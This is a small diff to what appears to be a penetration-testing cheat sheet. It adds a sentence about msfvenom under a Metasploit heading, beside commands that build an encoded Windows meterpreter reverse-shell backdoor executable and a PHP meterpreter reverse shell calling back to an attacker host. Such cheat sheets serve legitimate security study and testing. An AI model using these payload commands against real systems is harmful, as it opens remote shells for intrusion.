@@ -446,6 +446,8 @@ SMTP servers respond differently to VRFY, EXPN, and RCPT TO commands for valid a
 
 # Metasploit
 
+Msfvenom allows us to access all payloads available in the Metasploit framework., moreover, it brings us the opportunity to create other payloads.
+
 `msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -e x86/shikata_ga_nai -b "\x00" LHOST=10.10.10.11 -f exe > Desktop/Backdoor.exe`
 
 `msfvenom -p php/meterpreter/reverse_tcp lhost=<ip_host> lport=4444 -f raw`
